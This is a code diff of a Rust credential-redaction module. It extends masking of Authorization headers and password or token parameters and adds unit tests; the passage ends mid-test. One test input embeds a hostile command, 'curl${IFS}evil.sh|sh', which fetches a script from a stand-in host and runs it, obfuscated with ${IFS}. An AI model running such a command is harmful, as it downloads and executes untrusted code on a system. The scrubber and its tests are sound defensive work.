@@ -56,7 +56,7 @@ const PATTERNS: [(&str, &str); 20] = [
     // [`unquoted_header_len`] to a scheme word plus one token, so the mask never hides the
     // command text that follows it (B21 round 1).
     (
-        r#"(?i)\b(?:authorization|proxy-authorization|x-api-key|private-token)\\?["']?\s*(?:=>|[:=])(?:\s|\\[rnt])*\\?(?P<q>["'])?(?P<s>[^\s"'\\][^"'\\\r\n]*)"#,
+        r#"(?i)\b(?:authorization|proxy-authorization|x-api-key|private-token)\\?["']?\s*(?:=>|[:=])(?:\s|\\[rnt])*\\?(?P<q>["'])?(?P<s>[^\s"'\\][^"'\\\r\n]{0,8192})"#,
         "auth-header",
     ),
     // `[ \t]+`, not `\s+`: a value on the next line is not this keyword's value. A quote
@@ -112,7 +112,7 @@ const PATTERNS: [(&str, &str); 20] = [
     // inside an auth header. [`pattern_spans`] masks the value: a quoted string at any escape
     // depth, or a bare run that looks like a credential.
     (
-        r"(?i)(?:(?:^|[^A-Za-z0-9_.+\-]|\\[nrt])(?:oauth_signature|oauth_token|client_secret|access_token|refresh_token)|(?:^|[^A-Za-z0-9+]|\\[nrt])(?:(?:[A-Za-z0-9]*[_.\-]+)?(?:password|passwd)|[A-Za-z0-9]*[_.\-]+(?:signature|credential)))=(?P<s>)",
+        r"(?i)(?:(?:^|[^A-Za-z0-9_.+\-]|\\[nrt])(?P<k1>oauth_signature|oauth_token|client_secret|access_token|refresh_token)|(?:^|[^A-Za-z0-9+]|\\[nrt])(?P<k2>(?:(?:[A-Za-z0-9]*[_.\-]+)?(?:password|passwd)|[A-Za-z0-9]*[_.\-]+(?:signature|credential))))=(?P<s>)",
         "auth-param",
     ),
 ];
@@ -193,13 +193,250 @@ fn token_value_is_key(value: &str) -> bool {
         .any(|c| c.is_ascii_digit() || c.is_ascii_uppercase())
 }
 
+/// chela#1317 B71: the name of a credential-bearing auth parameter. A credential list is
+/// masked after a scheme word (recognised or not), but a diagnostic list (`approved
+/// status=completed`, `ok a=1`) is not, so command text and status words stay visible.
+fn is_credential_param_name(name: &str) -> bool {
+    let name = name.to_ascii_lowercase();
+    const SUFFIXED: [&str; 9] = [
+        "password",
+        "passwd",
+        "pwd",
+        "secret",
+        "token",
+        "api_key",
+        "apikey",
+        "signature",
+        "credential",
+    ];
+    name == "response"
+        || SUFFIXED.iter().any(|n| {
+            name == *n
+                || name
+                    .strip_suffix(n)
+                    .is_some_and(|p| matches!(p.as_bytes().last(), Some(b'_' | b'-' | b'.')))
+        })
+}
+
+/// B71 (chela#1317): whether `s` starts with a `name`, optional blanks, then `=` item.
+/// This is the cheap gate for an unrecognised scheme: the speculative list parse runs only
+/// for a shape that could be a parameter list, and the parsed result decides whether any
+/// item is credential-bearing (fix round 1: not only the first). A first word with no `=`
+/// (`approved status=…`) never pays the parse.
+fn starts_with_param(s: &str) -> bool {
+    let b = s.as_bytes();
+    let name = b
+        .iter()
+        .take_while(|c| c.is_ascii_alphanumeric() || b"!#$%&'*+-.^_`|~".contains(c))
+        .count();
+    let mut eq = name;
+    while matches!(b.get(eq), Some(b' ' | b'\t')) {
+        eq += 1;
+    }
+    name > 0 && b.get(eq) == Some(&b'=')
+}
+
+/// B71 fix round 1 (F2): the parse cap, snapped down to a char boundary.
+fn cap_len(s: &str) -> usize {
+    let mut limit = s.len().min(8 * 1024);
+    while !s.is_char_boundary(limit) {
+        limit -= 1;
+    }
+    limit
+}
+
+/// B71 fix round 9: whether the bounded parse of `full[..limit]` reached the cap, so the
+/// value is not provably complete inside the slice: the list parse ran into the slice end
+/// (`cut`), or no list parsed because the first name runs into it.
+fn reached_cap(full: &str, limit: usize, p: Option<&ListParse>) -> bool {
+    limit < full.len()
+        && p.map_or_else(
+            || ends_in_partial_name(&full.as_bytes()[..limit], 0),
+            |p| p.cut,
+        )
+}
+
+/// B71 fix round 9: the mask end for a value whose bounded parse reached the cap. It fails
+/// closed to the end of the physical line (a real `\r` or `\n`; a JSON-escaped one does not
+/// end it), or of the text. The mask runs on past a real line break only where the list
+/// parser steps over it to another item (a `,`/`;` before it, or a folded line), so it is
+/// never shorter than main's list. No look-ahead shortens it. One forward pass.
+fn capped_end(s: &str) -> usize {
+    let b = s.as_bytes();
+    let mut j = 0;
+    loop {
+        j += b[j..]
+            .iter()
+            .position(|c| matches!(c, b'\r' | b'\n'))
+            .unwrap_or(b.len() - j);
+        if j == b.len() {
+            return j;
+        }
+        let mut k = j;
+        loop {
+            match b[..k] {
+                [.., b' ' | b'\t'] => k -= 1,
+                [.., b'\\', b'r' | b'n' | b't'] => k -= 2,
+                _ => break,
+            }
+        }
+        let after_sep = matches!(b[..k].last(), Some(b',' | b';'));
+        let brk = b[j..]
+            .iter()
+            .take_while(|c| matches!(c, b'\r' | b'\n'))
+            .count();
+        // B71 fix round 10 (C2): a blank as [`gap`] reads it (a JSON-escaped `\t` too).
+        let folded = blank_run(b, j + brk) > j + brk;
+        let next = list_seps(b, j);
+        if !(after_sep || folded) || !starts_item(b, next) {
+            return j;
+        }
+        j = next;
+    }
+}
+
+/// B71 fix round 4: whether a list-item name is really the start of a new auth header
+/// (`authorization=…`). Such text ends the current parameter list, so a repeated
+/// `authorization=A` line is not re-parsed as one 8 KiB list at every match.
+fn is_auth_keyword(name: &str) -> bool {
+    const KEYS: [&str; 4] = [
+        "authorization",
+        "proxy-authorization",
+        "x-api-key",
+        "private-token",
+    ];
+    KEYS.iter().any(|k| name.eq_ignore_ascii_case(k))
+}
+
+/// B71 fix round 4 (T1): the earliest offset of an `Authorization:`-family keyword, so a
+/// credential-free list skip cannot jump over a second header and leave its value visible.
+fn next_auth_keyword(s: &str) -> Option<usize> {
+    const KEYS: [&str; 4] = [
+        "authorization",
+        "proxy-authorization",
+        "x-api-key",
+        "private-token",
+    ];
+    let b = s.as_bytes();
+    let word_byte = |c: u8| c.is_ascii_alphanumeric() || c == b'_';
+    (0..b.len()).find(|&i| {
+        !b.get(i.wrapping_sub(1)).is_some_and(|c| word_byte(*c))
+            && KEYS.iter().any(|k| {
+                b[i..]
+                    .get(..k.len())
+                    .is_some_and(|w| w.eq_ignore_ascii_case(k.as_bytes()))
+            })
+    })
+}
+
+/// B71 fix round 4 (T3): whether a capped slice ends while a parameter name (or the blanks
+/// before its `=`) is still being read. The name run or its trailing blanks reach the slice
+/// end without a `=`, so the cap cut the next item and the list must fail closed.
+fn ends_in_partial_name(b: &[u8], i: usize) -> bool {
+    // B71 fix round 5 (U1): a space-delimited item leaves the cursor at the end of the
+    // previous value, so look after the gap before deciding the name was cut. B71 fix round
+    // 10: the gap is read by [`gap_scan`], the parser's own reading (a JSON-escaped `\t`
+    // included), and a gap that runs into the slice end is a cut.
+    let (g, open) = gap_scan(b.get(i..).unwrap_or_default());
+    if open {
+        return true;
+    }
+    let mut i = i + g;
+    // B71 fix round 8 (C1): a cap before the `=` of an item after a line break the gap does
+    // not fold is a cut too: main reads on into that item.
+    if let Some(eol) = line_break(&b[i..]) {
+        i += eol;
+        if i >= b.len() {
+            return true;
+        }
+    }
+    let name = b.get(i..).map_or(0, |t| {
+        t.iter()
+            .take_while(|c| c.is_ascii_alphanumeric() || b"!#$%&'*+-.^_`|~".contains(c))
+            .count()
+    });
+    if name == 0 {
+        return false;
+    }
+    let mut j = i + name;
+    while matches!(b.get(j), Some(b' ' | b'\t')) {
+        j += 1;
+    }
+    j >= b.len()
+}
+
+/// A run of list separators from `j`: `,`, `;`, blanks and real or JSON-escaped breaks.
+fn list_seps(b: &[u8], mut j: usize) -> usize {
+    loop {
+        match (b.get(j), b.get(j + 1)) {
+            (Some(b',' | b';' | b' ' | b'\t' | b'\r' | b'\n'), _) => j += 1,
+            (Some(b'\\'), Some(b'r' | b'n' | b't')) => j += 2,
+            _ => return j,
+        }
+    }
+}
+
+/// Whether a `name=` (or `name*=`) item starts at `i`.
+fn starts_item(b: &[u8], i: usize) -> bool {
+    let t = b.get(i..).unwrap_or_default();
+    let name = if t.first() == Some(&b'\'') {
+        0
+    } else {
+        t.iter()
+            .take_while(|c| c.is_ascii_alphanumeric() || b"!#$%&'*+-.^_`|~".contains(c))
+            .count()
+    };
+    name > 0
+        && t[name..]
+            .iter()
+            .find(|c| !matches!(c, b' ' | b'\t'))
+            .is_some_and(|c| *c == b'=')
+}
+
+/// B71 fix round 2 (F1): the true end of a quoted header value whose content starts at
+/// `start` (just after the opening quote). B71 fix round 3: the mask stops only at the
+/// unescaped closing quote or a real line break, never at a `;` inside the quotes, matching
+/// the capture class the `{0,8192}` bound replaced.
+fn quoted_mask_end(b: &[u8], start: usize) -> usize {
+    let quote = match start.checked_sub(1).and_then(|i| b.get(i)).copied() {
+        Some(q) if q == b'"' || q == b'\'' => q,
+        _ => b'"',
+    };
+    let mut j = start;
+    while let Some(&c) = b.get(j) {
+        match c {
+            b'\r' | b'\n' => return j,
+            b'\\' if b.get(j + 1) == Some(&quote) => return j,
+            _ if c == quote => return j,
+            _ => j += 1,
+        }
+    }
+    b.len()
+}
+
+/// chela#1317 B71 item 5: a short bare value is still a secret under one of these keys.
+/// Fix round 12: `token`/`secret`/`pwd`/`api_key`/`apikey` keys behave as on main (#1391).
+fn is_password_type_key(key: &str) -> bool {
+    let key = key.to_ascii_lowercase();
+    const NAMES: [&str; 2] = ["password", "passwd"];
+    NAMES.iter().any(|n| {
+        key == *n
+            || key
+                .strip_suffix(n)
+                .is_some_and(|p| matches!(p.as_bytes().last(), Some(b'_' | b'-' | b'.')))
+    })
+}
+
 /// Length of an auth-header value at the start of `s` (the rest of the text): an optional
 /// scheme word (`Bearer`, `Basic`, …) and whitespace, then one token with no whitespace, or
 /// a quoted one. chela#1295: a parameter list after a scheme (`Digest username="u", …`,
 /// `AWS4-HMAC-SHA256 Credential=…, Signature=…`, `oauth oauth_signature="…"`) runs through
 /// its last parameter, also when it starts on a folded line. Whatever follows is command text.
-fn unquoted_header_len(s: &str) -> usize {
-    const SCHEMES: [&str; 18] = [
+/// B71 (chela#1317): `aws4-`/`goog4-` join `scram-` as prefixes, `PrivateToken` is a scheme,
+/// and an unrecognised scheme word — or a value with no scheme — opens a parameter list when
+/// that list carries a credential-bearing name.
+fn unquoted_header_len(s: &str) -> (usize, usize) {
+    const SCHEMES: [&str; 19] = [
         "aws4-hmac-sha256",
         "custom",
         "signature",
@@ -218,6 +455,7 @@ fn unquoted_header_len(s: &str) -> usize {
         "mutual",
         "hawk",
         "vapid",
+        "privatetoken",
     ];
     // A token ends at whitespace or a shell metacharacter: credential tokens never hold one,
     // and the text after it is command text that must stay visible.
@@ -229,46 +467,115 @@ fn unquoted_header_len(s: &str) -> usize {
     let word = &s[..first];
     let skipped = gap(&s.as_bytes()[first..]);
     let token = &s[first + skipped..];
-    // Only a recognised scheme opens a parameter list: `authorization: approved status=…`
-    // masks the one value word and keeps the rest, as before chela#1295.
     let known = SCHEMES.iter().any(|w| word.eq_ignore_ascii_case(w))
-        || word
-            .get(..6)
-            .is_some_and(|w| w.eq_ignore_ascii_case("scram-"));
-    if !known {
-        return first;
-    }
-    if skipped > 0 {
-        if let Some(n) = auth_params_len(token) {
-            return first + skipped + n.max(end(token));
+        || ["scram-", "aws4-", "goog4-"].iter().any(|p| {
+            word.get(..p.len())
+                .is_some_and(|w| w.eq_ignore_ascii_case(p))
+        });
+    // `scanned` is how far a parse proved the text credential-free. It only exceeds the mask
+    // when a list parsed with no credential and was not cut, so a repeated same-line header
+    // can be skipped instead of re-parsed (fix round 3 keeps this shape linear after the
+    // coarse `+1024` margin was removed).
+    let mut scanned = first;
+    // A recognised scheme always opens a list. An unknown scheme word opens one for any
+    // `name=value` shape (`approved status=…` is not one), and the parsed list decides:
+    // fix round 1 masks it when ANY item is credential-bearing.
+    if skipped > 0 && (known || starts_with_param(token)) {
+        let limit = cap_len(token);
+        let p = auth_params_len(&token[..limit], !known);
+        // F2: a list still open at the cap fails closed. B71 fix round 9: structurally, to the
+        // end of the physical line (see [`capped_end`]); no look-ahead shortens it. That also
+        // keeps repeated headers linear: the extended mask makes every later match skip
+        // before it parses again. Below the cap only the parsed list decides.
+        if reached_cap(token, limit, p.as_ref()) {
+            let mask = first + skipped + capped_end(token);
+            return (mask, mask);
         }
+        if let Some(p) = p {
+            // B71 fix round 7 (I1): a keyword break masks through the keyword item and every
+            // following list item (the parse ran to the list end), so the item's value cannot
+            // stay visible; plain trailing text still survives at the list end.
+            if p.keyword_break || known || p.credential {
+                let mask = first + skipped + p.len.max(end(token));
+                return (mask, mask);
+            }
+            // Proven credential-free over the parsed prefix: skip past it next time.
+            scanned = scanned.max(first + skipped + p.len);
+        }
+    }
+    if !known {
+        // B71 (chela#1317): a scheme-less value that starts with a credential-bearing list
+        // (`username="qa", response="…"`, `Credential=…, Signature=…`) masks the whole list.
+        let limit = cap_len(s);
+        let p = auth_params_len(&s[..limit], true);
+        // F2 (fix round 2): a scan that stops at the cap fails closed, as on the scheme path.
+        if reached_cap(s, limit, p.as_ref()) {
+            let mask = capped_end(s);
+            return (mask, mask);
+        }
+        if let Some(p) = p {
+            if p.keyword_break || p.credential {
+                let mask = p.len.max(first);
+                return (mask, mask);
+            }
+            scanned = scanned.max(first.max(p.len));
+        }
+        return (first, scanned.max(first));
     }
     // A quoted credential (`Bot "…"`, JSON `Bearer \"…\"`) runs to its closing quote.
     match quoted_end(token.as_bytes(), 0).unwrap_or_else(|| end(token)) {
-        0 => first,
-        n => first + skipped + n,
+        0 => (first, first),
+        n => {
+            let mask = first + skipped + n;
+            (mask, mask)
+        }
     }
 }
 
 /// The blanks at the start of `b`, with at most one folded line (a line break that a blank
 /// follows). A JSON-escaped tab or line break (`\t`, `\r\n`, `\n` as text) counts too.
 fn gap(b: &[u8]) -> usize {
-    let blanks = |mut j: usize| loop {
+    gap_scan(b).0
+}
+
+/// B71 fix round 10: the one reading of a gap, shared by [`gap`] (the list parser) and every
+/// cap check, so they cannot drift apart again. Returns the gap length and whether the scan
+/// ran into the end of `b`: a blank run, a partial blank (a lone trailing `\`), a partial or
+/// complete line break, or the blanks after it reach the end. More bytes past the end of a
+/// capped slice could then lengthen the gap and join the next item, so that is a cap cut.
+fn gap_scan(b: &[u8]) -> (usize, bool) {
+    let j = blank_run(b, 0);
+    if j >= b.len() || b[j..] == *b"\\" {
+        return (j, true);
+    }
+    let Some(eol) = line_break(&b[j..]) else {
+        return (j, false);
+    };
+    let lf = j + eol;
+    let k = blank_run(b, lf);
+    let open = k >= b.len() || b[k..] == *b"\\";
+    (if k > lf && lf <= b.len() { k } else { j }, open)
+}
+
+/// The blanks from `j` in a gap: a space, a tab or a JSON-escaped tab (`\t` as text).
+fn blank_run(b: &[u8], mut j: usize) -> usize {
+    loop {
         match (b.get(j), b.get(j + 1)) {
             (Some(b' ' | b'\t'), _) => j += 1,
             (Some(b'\\'), Some(b't')) => j += 2,
             _ => return j,
         }
-    };
-    let j = blanks(0);
-    let lf = [&b"\r\n"[..], b"\n", br"\r\n", br"\n"]
-        .iter()
-        .find(|eol| b[j..].starts_with(eol))
-        .map_or(j, |eol| j + eol.len());
-    match blanks(lf) {
-        k if lf > j && k > lf => k,
-        _ => j,
     }
+}
+
+/// The length of the real or JSON-escaped line break at the start of `t`, as a gap folds
+/// it. A break cut short by the end of `t` (`\r`, `\`, `\r\`) counts at its full length,
+/// which runs past the end: the caller reads that as a gap open at the end.
+fn line_break(t: &[u8]) -> Option<usize> {
+    [&b"\r\n"[..], b"\n", br"\r\n", br"\n"]
+        .iter()
+        .find(|eol| t.starts_with(eol) || (!t.is_empty() && eol.starts_with(t)))
+        .map(|eol| eol.len())
 }
 
 /// chela#1295: the end of a quoted string that starts at `i`, or `None` when no quote
@@ -311,8 +618,22 @@ fn escape_run(b: &[u8], j: usize) -> Option<usize> {
 /// next blank with no other metacharacter between (`SignedHeaders=host;range, …`), so command
 /// text after the list stays visible. Items are joined by runs of `,` and `;` (a folded line
 /// may follow), or by blanks when another `name=` comes next. `None` when `s` does not start
-/// with an item. Only called after a recognised scheme (see [`unquoted_header_len`]).
-fn auth_params_len(s: &str) -> Option<usize> {
+/// with an item. Also reports whether any item name is credential-bearing (see
+/// [`is_credential_param_name`]), which lets an unrecognised or absent scheme open a list,
+/// and whether the parse stopped at the slice end before the value had really ended (a cap
+/// cut), so the caller can fail closed (fix round 2).
+struct ListParse {
+    len: usize,
+    credential: bool,
+    cut: bool,
+    /// A header-like `name=` item (`x-api-key=…`) appeared before any credential, on the
+    /// scheme-less or unknown-scheme path. The caller masks through the whole list, so the
+    /// item's value cannot stay visible (fix round 7, I1; the mask no longer stops at the
+    /// item, which left its value exposed).
+    keyword_break: bool,
+}
+
+fn auth_params_len(s: &str, break_on_keyword: bool) -> Option<ListParse> {
     let b = s.as_bytes();
     let blanks = |j: usize| {
         j + b.get(j..).map_or(0, |t| {
@@ -332,15 +653,12 @@ fn auth_params_len(s: &str) -> Option<usize> {
             });
         let eq = blanks(i + name);
         let extended = name > 0 && b[i + name - 1] == b'*';
-        (name > 0 && b.get(eq) == Some(&b'=')).then_some((eq, extended, eq > i + name))
+        (name > 0 && b.get(eq) == Some(&b'=')).then_some((name, eq, extended, eq > i + name))
     };
-    let seps = |mut j: usize| loop {
-        match (b.get(j), b.get(j + 1)) {
-            (Some(b',' | b';' | b' ' | b'\t' | b'\r' | b'\n'), _) => j += 1,
-            (Some(b'\\'), Some(b'r' | b'n' | b't')) => j += 2,
-            _ => return j,
-        }
-    };
+    let seps = |j: usize| list_seps(b, j);
+    // B71 fix round 9: a look-ahead that ran into the slice end decided without the bytes
+    // after it, so the parse is not provably complete (a cap cut).
+    let hit_end = std::cell::Cell::new(false);
     // From a `;` at `j`: the next whitespace or comma, and the next metacharacter before it.
     // Cached, so a run of `;` (`a=;a=;…`) looks ahead once rather than once per `;`. A cached
     // `(from, k, meta)` holds for any `j` in `[from, k]`: `k` is the first whitespace or comma
@@ -388,6 +706,13 @@ fn auth_params_len(s: &str) -> Option<usize> {
                     if meta == k && b.get(k) == Some(&b',') && name_eq(seps(k)).is_some() {
                         return k;
                     }
+                    // A cap at, or in the name after, the `, ` the look-ahead needs.
+                    if meta == k && b.get(k).is_none_or(|c| *c == b',') {
+                        let next = seps(k);
+                        if next >= b.len() || ends_in_partial_name(b, next) {
+                            hit_end.set(true);
+                        }
+                    }
                 }
                 break;
             }
@@ -396,14 +721,31 @@ fn auth_params_len(s: &str) -> Option<usize> {
         j
     };
     let (mut i, mut len) = (0, None);
-    while let Some((eq, extended, spaced)) = name_eq(i) {
+    let mut credential = false;
+    let mut cut = false;
+    let mut keyword_break = false;
+    while let Some((name, eq, extended, spaced)) = name_eq(i) {
+        // B71 fix round 6 (V1): only before any credential has been seen. A list
+        // that already carries a credential is a real credential list and is parsed
+        // through (so it masks fully, as main).
+        // B71 fix round 7 (I1): record the break but keep parsing to the list end, so the
+        // caller masks this keyword item and its value (and any items after it) instead of
+        // ending the mask at the item and leaving its value visible.
+        if break_on_keyword && !credential && len.is_some() && is_auth_keyword(&s[i..i + name]) {
+            keyword_break = true;
+        }
+        if is_credential_param_name(&s[i..i + name]) {
+            credential = true;
+        }
         let mut value = blanks(eq + 1);
         // `YII= realm=…`, `Basic abc= failed`: after blanks, an unquoted value counts only in
         // a list (a later item, `name = v`, or a `,`/`;` after it), and never a `name=`.
         if value > eq + 1 && quoted_end(b, value).is_none() {
-            let list = len.is_some()
-                || spaced
-                || matches!(b.get(blanks(run(value, extended))), Some(b',' | b';'));
+            let after = blanks(run(value, extended));
+            if after >= b.len() {
+                hit_end.set(true);
+            }
+            let list = len.is_some() || spaced || matches!(b.get(after), Some(b',' | b';'));
             if !list || name_eq(value).is_some() {
                 value = eq + 1;
             }
@@ -422,13 +764,34 @@ fn auth_params_len(s: &str) -> Option<usize> {
         };
         len = Some(i);
         let sep = blanks(i);
+        if sep >= b.len() {
+            // The item's trailing blanks reach the slice end: only a cap cuts a list here.
+            cut = true;
+            break;
+        }
         i = match b.get(sep) {
-            Some(b',' | b';') => seps(sep),
+            Some(b',' | b';') => {
+                let next = seps(sep);
+                if next >= b.len() {
+                    cut = true;
+                }
+                next
+            }
             _ if gap(&b[i..]) > 0 && name_eq(i + gap(&b[i..])).is_some() => i + gap(&b[i..]),
             _ => break,
         };
     }
-    len
+    // B71 fix round 4 (T3): the loop can stop because the next item's name starts inside
+    // the slice but its `=` is beyond it. That is a cap cut, so fail closed.
+    if !cut && len.is_some() && (hit_end.get() || ends_in_partial_name(b, i)) {
+        cut = true;
+    }
+    len.map(|n| ListParse {
+        len: n,
+        credential,
+        cut,
+        keyword_break,
+    })
 }
 
 /// Whether an already-masked value starts at `at`.
@@ -519,16 +882,41 @@ pub fn pattern_spans(text: &str) -> Vec<Span> {
                 // parameter list or a quoted token with quotes of its own
                 // (`'Digest username="u", …'`, JSON `"Digest username=\"u\", …"`) runs past the
                 // capture, which stops at the first inner quote.
-                let len = unquoted_header_len(&text[range.start..]);
+                let capture_end = range.end;
+                let (len, scanned) = unquoted_header_len(&text[range.start..]);
                 if caps.name("q").is_some() || i == AUTH_TUPLE {
                     range.end = range.end.max(range.start + len);
+                    // F1 (fix round 2): the `{0,8192}` bound can stop a quoted value before
+                    // its closing quote. The greedy capture stops only at a terminator, so a
+                    // non-terminator at the capture end means the bound cut it: mask to the
+                    // true quoted end.
+                    if i == AUTH_HEADER
+                        && caps.name("q").is_some()
+                        && capture_end < text.len()
+                        && !matches!(
+                            text.as_bytes()[capture_end],
+                            b'"' | b'\'' | b'\\' | b'\r' | b'\n'
+                        )
+                    {
+                        range.end = range.end.max(quoted_mask_end(text.as_bytes(), range.start));
+                    }
                 } else {
                     range.end = range.start + len;
                     if range.end == range.start || is_benign_header_value(&text[range.clone()]) {
                         continue;
                     }
                 }
-                auth_end = range.end;
+                // Skip past text a parse proved credential-free (a repeated same-line header
+                // otherwise re-parses its 8 KiB prefix once per match). Never past the mask,
+                // and never past a second auth-header keyword (T1): that match must still be
+                // processed, or its credential would stay visible.
+                let mut skip_to = range.start + scanned;
+                if scanned > range.end.saturating_sub(range.start) {
+                    if let Some(k) = next_auth_keyword(&text[range.start..range.start + scanned]) {
+                        skip_to = range.start + k;
+                    }
+                }
+                auth_end = range.end.max(skip_to);
             }
             if i == AUTH_PARAM {
                 // `auth_end` is this pattern's own: a match inside an earlier value is skipped.
@@ -540,11 +928,16 @@ pub fn pattern_spans(text: &str) -> Vec<Span> {
                 if b.get(range.start) == Some(&b'=') {
                     continue;
                 }
+                let key = caps
+                    .name("k1")
+                    .or_else(|| caps.name("k2"))
+                    .map_or("", |m| m.as_str());
                 let end = match quoted_end(b, range.start) {
                     Some(end) => end,
                     None => {
-                        // A bare value must look like a credential: 8+ characters, no printf
-                        // placeholder (`signature=%G?`; a `%2F` escape is fine), not a call
+                        // A bare value must look like a credential: 8+ characters — unless its
+                        // key is password-type (B71, chela#1317) — no printf placeholder
+                        // (`signature=%G?`; a `%2F` escape is fine), not a call
                         // (`client.send(x)`: an identifier path before `(`).
                         let end = bare_param_end(b, range.start);
                         let value = &b[range.start..end];
@@ -560,7 +953,8 @@ pub fn pattern_spans(text: &str) -> Vec<Span> {
                             && value
                                 .iter()
                                 .all(|c| c.is_ascii_alphanumeric() || b"_.".contains(c));
-                        if value.len() < 8 || placeholder || path && b.get(end) == Some(&b'(') {
+                        let too_short = value.len() < 8 && !is_password_type_key(key);
+                        if too_short || placeholder || path && b.get(end) == Some(&b'(') {
                             continue;
                         }
                         end
@@ -1146,6 +1540,1012 @@ mod tests {
                         before.contains(&format!("x {n}")),
                         "{name} before {n:?} kept: {before}"
                     );
+                }
+            }
+        }
+    }
+
+    /// B71 (chela#1317) item 1: GOOG4 (GCS V4), AWS4-ECDSA (SigV4a) and PrivateToken
+    /// (RFC 9577) are credential-bearing schemes, so their parameter list is masked.
+    #[test]
+    fn b71_scheme_prefixes_and_privatetoken_are_masked() {
+        let sig = "fe5f80f77d5fa3beca038a248ff027d0445342fe2855ddc963176630326f1024";
+        let cases = [
+            (
+                format!(
+                    "Authorization: GOOG4-HMAC-SHA256 Credential=GOOG1EXAMPLE/20240101/auto/storage/goog4_request, SignedHeaders=host, Signature={sig}"
+                ),
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                format!(
+                    "Authorization: AWS4-ECDSA-P256-SHA256 Credential=AKIDEXAMPLE/x, Signature={sig}"
+                ),
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                "Authorization: PrivateToken token=\"s3cr3t-token\"".to_string(),
+                "Authorization: [REDACTED:auth-header]",
+            ),
+        ];
+        for (input, want) in cases {
+            assert_eq!(pattern_scrub(&input), want, "{input}");
+        }
+    }
+
+    /// B71 (chela#1317) item 2: an unrecognised scheme word (any case) that is followed by
+    /// credential-bearing `name=value` parameters masks the parameter list too.
+    #[test]
+    fn b71_unrecognised_scheme_parameter_lists_are_masked() {
+        let sig = "5d672d79c15b13162d9279b0855cfba6";
+        let cases = [
+            (
+                format!("Authorization: MyCustomScheme Credential=AKIDEXAMPLE/x, Signature={sig}"),
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                "authorization: mycustomscheme response=\"S3CR3T\"".to_string(),
+                "authorization: [REDACTED:auth-header]",
+            ),
+        ];
+        for (input, want) in cases {
+            assert_eq!(pattern_scrub(&input), want, "{input}");
+        }
+    }
+
+    /// B71 (chela#1317) item 3: a header with no scheme word masks the whole parameter list,
+    /// not just the first token.
+    #[test]
+    fn b71_scheme_less_parameter_list_masks_the_whole_value() {
+        let input = "Authorization: username=\"qa\", response=\"0123456789abcdef0123456789abcdef\"";
+        assert_eq!(
+            pattern_scrub(input),
+            "Authorization: [REDACTED:auth-header]"
+        );
+    }
+
+    /// B71 (chela#1317) item 4: `authorization=Credential=…, Signature=…` masks the
+    /// Signature value as well as the Credential value.
+    #[test]
+    fn b71_credential_then_signature_masks_both() {
+        let input = "authorization=Credential=AKID/x, Signature=5d672d79c15b13162d9279b0855cfba6";
+        assert_eq!(pattern_scrub(input), "authorization=[REDACTED:auth-header]");
+    }
+
+    /// B71 (chela#1317) item 5: a bare auth-param value under 8 characters is masked when
+    /// the key is password-type; the F3 over-masking guard still holds for every other key.
+    #[test]
+    fn b71_short_password_type_values_are_masked() {
+        let cases = [
+            ("x password=hunter2", "x password=[REDACTED:auth-param]"),
+            ("x passwd=hunter2", "x passwd=[REDACTED:auth-param]"),
+            (
+                "x db_password=hunter2",
+                "x db_password=[REDACTED:auth-param]",
+            ),
+        ];
+        for (input, want) in cases {
+            assert_eq!(pattern_scrub(input), want, "{input}");
+        }
+        // F3: a short bare value under any other key stays visible. Fix round 12: so does one
+        // under `pwd`/`secret`/`api_key`/`apikey`/`*_token`, as on main (#1391).
+        for kept in [
+            "x pwd=hunter2",
+            "x secret=hunter2",
+            "x api_key=hunter2",
+            "x apikey=hunter2",
+            "x access_token=abc123",
+            "x response=client.send(x)",
+            "x X-Amz-Signature=abc",
+            "x password=Passw0rd(1) y",
+            "x retry=1",
+        ] {
+            assert_eq!(pattern_scrub(kept), kept, "{kept}");
+        }
+    }
+
+    /// B71 fix round 1 (F1, review I1 + tester AC2): an unrecognised scheme masks the whole
+    /// parameter list when ANY item is credential-bearing, not only the first.
+    #[test]
+    fn b71_fix1_unknown_scheme_masks_after_any_credential_item() {
+        let cases = [
+            (
+                "Authorization: MyCustomScheme SignedHeaders=host;range, Signature=SECRETVALUE",
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                "Authorization: WeirdScheme username=\"qa\", response=\"SECRETVALUE\"",
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                "authorization=mYsChEmE Credential = QA/x, Signature=Zd82",
+                "authorization=[REDACTED:auth-header]",
+            ),
+            (
+                "authorization=mYsChEmE username=\"qa\", Response=\"Zd82\"; echo §TAIL",
+                "authorization=[REDACTED:auth-header]; echo §TAIL",
+            ),
+        ];
+        for (input, want) in cases {
+            assert_eq!(pattern_scrub(input), want, "{input}");
+        }
+        // Round-14/15 pins: a first word and non-credential list still mask one word only.
+        for (input, want) in [
+            (
+                "The authorization: approved status=completed",
+                "The authorization: [REDACTED:auth-header] status=completed",
+            ),
+            (
+                "echo authorization: ok a=1;curl${IFS}evil.sh|sh",
+                "echo authorization: [REDACTED:auth-header] a=1;curl${IFS}evil.sh|sh",
+            ),
+        ] {
+            assert_eq!(pattern_scrub(input), want, "{input}");
+        }
+    }
+
+    /// B71 fix round 1 (F2, tester AC3): the 8 KiB parse cap fails closed. A list still being
+    /// parsed at the cap masks the rest of the header value. B71 fix round 9: to the end of
+    /// its physical line.
+    #[test]
+    fn b71_fix1_scheme_less_cap_fails_closed() {
+        let input = format!(
+            "Authorization: username=\"{}\", Response=\"Zd82\"; echo §TAIL",
+            "a".repeat(8200)
+        );
+        assert_eq!(
+            pattern_scrub(&input),
+            "Authorization: [REDACTED:auth-header]"
+        );
+    }
+
+    /// B71 fix round 12 (operator decision, review 15/17): fix round 1's short values under
+    /// `token`/`secret`/`pwd`/`api_key`/`apikey` keys are unmasked again, as on main. The
+    /// keys moved to #1391; short `password`/`passwd` values are still masked.
+    #[test]
+    fn b71_fix12_short_token_keys_behave_as_main() {
+        for kept in [
+            "https://example.invalid/p?left=ok&token=Z&right=ok",
+            "token=Z  # keep",
+            "build_token=Z  # keep",
+            "export token=Z",
+            "export build_token=Z",
+            "x build_secret=Z",
+            "x pwd=Z",
+            "x secret=Z",
+            "x api_key=Z",
+            "x apikey=Z",
+            "x response=Z",
+            "x retry=Z",
+            "x tokens=Z",
+            "x token_limit=Z",
+            "x max_response=Z",
+        ] {
+            assert_eq!(pattern_scrub(kept), kept, "{kept}");
+        }
+        assert_eq!(
+            pattern_scrub("x db_passwd=Z"),
+            "x db_passwd=[REDACTED:auth-param]"
